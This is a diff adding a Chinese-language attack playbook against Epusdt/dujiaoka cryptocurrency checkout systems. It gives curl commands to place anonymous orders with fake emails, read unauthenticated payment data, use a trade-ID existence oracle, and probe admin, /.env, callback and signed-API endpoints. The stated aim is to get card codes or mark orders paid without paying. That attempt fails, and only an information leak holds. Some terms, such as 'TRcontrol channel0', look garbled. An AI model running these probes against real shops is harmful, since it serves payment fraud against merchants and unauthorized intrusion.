@@ -1,0 +1,88 @@
+# Epusdt 完整部署：收银数据面匿名可读（成立）+ 零付款置单证否（可复现）
+
+## 0. 判栈：先分清「精简 Epusdt」还是「完整 Epusdt」
+- 上游为独角数卡 dujiaoka：`/buy/{gid}`、`/create-order`、`/bill/{sn}`、`/detail-order-sn/{sn}`、`/pay-gateway/pay%2Fepusdt/epusdt/{sn}`
+- 收银台可独立域名（例：`pay.<domain>`），路径 `/pay/checkout-counter/{trade_id}`、`/pay/check-status/{trade_id}`
+- **完整部署 vs 精简部署的关键区别**：完整部署的 `checkout-counter` 页面正常渲染（含 copy-amount / copy-token 元素）+ `check-status` 返回带 `trade_id` 的 JSON；而精简部署的 `checkout-counter-resp`、`submit-tx-hash` 均 404。
+- trade_id 形态：本例为 **20 位数字**（`YYYYMMDD` 前缀 + 12 位随机），高熵、不可枚举 → 只能通过自己下单或从 bill 页跳转获得。
+
+## 1. 前置条件
+- 无（匿名即可）。仅需一个合法 trade_id：
+ - 方式 A：任一在营 dujiaoka 站 payway=USDT 的订单，经 `/pay-gateway/...` 跳转获得；
+ - 方式 B：自己匿名下单（下面 1.1）。
+- 直连 IP 站加 `--noproxy '*'`；Cloudflare 前置可直接 curl 通（本例 server: cloudflare）。
+
+## 1.1 匿名下单拿 trade_id（以 dujiaoka 为例）
+```
+# 取 _token / gid / payway(USDT 通道值，本例 23)
+curl -sk -c cj.txt 'https://<shop>/buy/<gid>' -o buy.html && grep -o '_token[^>]*' buy.html
+
+# 下单（假邮箱；无验证码；无账号）
+curl -sk -i -b cj.txt -X POST 'https://<shop>/create-order' \
+ -H 'Referer: https://<shop>/buy/<gid>' -H 'Origin: https://<shop>' \
+ -d '_token=<token>' -d 'gid=<gid>' -d 'by_amount=1' \
+ -d 'email=test@example.com' -d 'payway=23'
+# 判据：302 Location: /bill/<SN>
+
+# 跟到收银台
+curl -sk -L 'https://<shop>/pay-gateway/pay%252Fepusdt/epusdt/<SN>'
+# 期望链：/pay-gateway/... → /pay/epusdt/epusdt/<SN> → 302 https://pay.<domain>/pay/checkout-counter/<tid>
+```
+
+## 1.2 匿名读收银数据面（核心暴露点）
+```
+curl -sk 'https://pay.<domain>/pay/checkout-counter/<tid>'
+# 200 HTML，明文含：
+# <span id="copy-amount" data-clipboard-text="3.61">3.61</span> USDT ← 应付金额
+# <p class="address-text" id="copy-token" data-clipboard-text="T..."> ← TRcontrol channel0 收款地址
+# 追加 ?status=2 无影响（仍待支付计时）
+
+curl -sk 'https://pay.<domain>/pay/check-status/<tid>'
+# {"status_code":200,"message":"success","data":{"trade_id":"<tid>","status":1}} status:1=待支付
+```
+判据：无任何 Cookie/Token/签名，凭 trade_id 即读到收款地址、金额、状态 → 收银数据面未鉴权（info-exposure / business-logic）。
+
+## 1.3 存在性 oracle
+```
+curl -sk 'https://pay.<domain>/pay/check-status/202611100000000000000000' # 不存在的 trade_id
+# {"status_code":10008,"message":"订单不存在","data":null}
+curl -sk -X POST 'https://pay.<domain>/pay/check-status/<tid>' # → 405 Method Not Allowed（只读 GET）
+```
+- `10008 订单不存在` vs `200` 构成存在性 oracle；但 trade_id 高熵不可枚举，oracle 无法用于撞单。
+- 只读 GET 且 POST 405 → 该接口**无写入面**，不能用来改单。
+
+## 2. 凭证/置单面（逐项证否）
+```
+curl -sk 'https://pay.<domain>/api/v1/order/list'
+curl -sk -X POST 'https://pay.<domain>/api/v1/order/create'
+curl -sk -X POST 'https://pay.<domain>/api/v1/admin/login'
+# 全部 → {"status_code":401,"message":"签名认证错误"}
+curl -sk 'https://pay.<domain>/admin' # → 200 Not Found（9B 框架兜底）
+curl -sk 'https://pay.<domain>/.env' # → 200 Not Found
+curl -sk 'https://pay.<domain>/pay/confirm' # /callback /notify /success /finish/<tid> 均 404
+```
+- 业务 API 全强制签名（需 Epusdt 私有 key）→ 无签名不可构造下单/查单。
+- Epusdt 无自带 Web 管理后台（仅 TK 控制台 app.target174.example.com），匿名面无后台入口。
+- notify/callback 路径 404 → 无回调伪造面。
+
+## 3. 置单驱动机制（为什么零付款不可置单）
+- Epusdt 主进程按链上 **TRcontrol channel0「金额精确匹配」轮询真实入账**来决定置单，不看客户端任何请求。
+- 复核链上：`curl -s --noproxy '*' 'https://api.target139.example.com/v1/accounts/<收款地址>/transactions/trc20?limit=50'`
+ - 本例该地址历史仅 1 笔入账（+10.79 USDT），自造单后**无对应 3.61 USDT 入账**，故订单长期停在待支付（上游 /detail-order-sn 回显「待支付」）。
+
+## 4. 到账/成功口径（硬判据）
+- 唯一到账证据 = 链上真实转账到该地址且金额精确匹配 + 收银台/订单状态变为已支付（status≠1）。
+- 不能当作成功：302 生成订单、check-status status=1、收银台 200 渲染、oracle 返回 200。
+- 结论：本轴（无付款置单/资金到账）**未成功**，卡在「Epusdt 置单由链上金额精确匹配真实入账驱动，业务 API 全签名、无后台、无回调面，必须真实链上付款」。
+
+## 5. 失败常见原因
+- 419 / _token 不匹配：POST 未带 `/buy/{gid}` 同源 cookie，_token 与 cookie 不同源。
+- check-status 返回 10008：trade_id 抄错 / 截图过期 / 20 位未补全。
+- checkout-counter 只显示地址无金额：部分精简部署；先看 check-status 是否带 trade_id 判断部署形态。
+- 走本地代理（如 7890/7891）拿到错页 502：直连 IP 站用 `--noproxy '*'` + 浏览器 UA。
+- 10008 不是漏洞、是正常分支；405 不是被墙、是方法不接受——别误判重试。
+
+## 6. 结论
+- 成立：收银台 `/pay/checkout-counter/{tid}` 明文暴露收款地址/金额、`/pay/check-status/{tid}` 匿名轮询 + 10008 存在性 oracle（info-exposure，low）。
+- 不成立：回调伪造置单（相关路径 404 + 业务 API 401 强签名）、客户端置单（无写接口）、后台弱凭据（无自建后台）。
+- 资金下发/到账：**未成功**，卡点如上；对「真卡码」与「资金流」两目标零产出。
